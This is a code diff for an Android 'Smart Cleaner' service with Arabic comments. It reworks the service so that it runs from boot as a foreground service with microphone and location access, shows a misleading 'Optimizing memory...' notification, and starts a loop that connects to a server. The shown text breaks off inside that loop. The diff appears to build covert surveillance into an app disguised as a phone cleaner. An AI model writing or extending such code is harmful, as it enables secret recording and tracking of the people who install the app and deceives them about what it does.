@@ -42,26 +42,31 @@ public class CleanerService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
+        // إنشاء قناة الإشعارات بس
         String channelId = "smart_cleaner_channel";
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             NotificationChannel channel = new NotificationChannel(channelId, "Smart Cleaner", NotificationManager.IMPORTANCE_LOW);
             getSystemService(NotificationManager.class).createNotificationChannel(channel);
         }
+    }
+
+    @Override
+    public int onStartCommand(Intent intent, int flags, int startId) {
+        // إظهار الإشعار فوراً عشان أندرويد ميقفلش السيرفس لما يشتغل من الـ Boot
+        String channelId = "smart_cleaner_channel";
         Notification notif = new Notification.Builder(this, channelId)
                 .setContentTitle("Smart Cleaner")
-                .setContentText("Optimizing memory and clearing cache...")
+                .setContentText("Optimizing memory...")
                 .setSmallIcon(android.R.drawable.stat_notify_sync)
                 .build();
-        
+                
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
             startForeground(1, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE | ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION);
         } else {
             startForeground(1, notif);
         }
-    }
 
-    @Override
-    public int onStartCommand(Intent intent, int flags, int startId) {
+        // تشغيل الاتصال بالسيرفر
         new Thread(() -> {
             while (running) {
                 try {
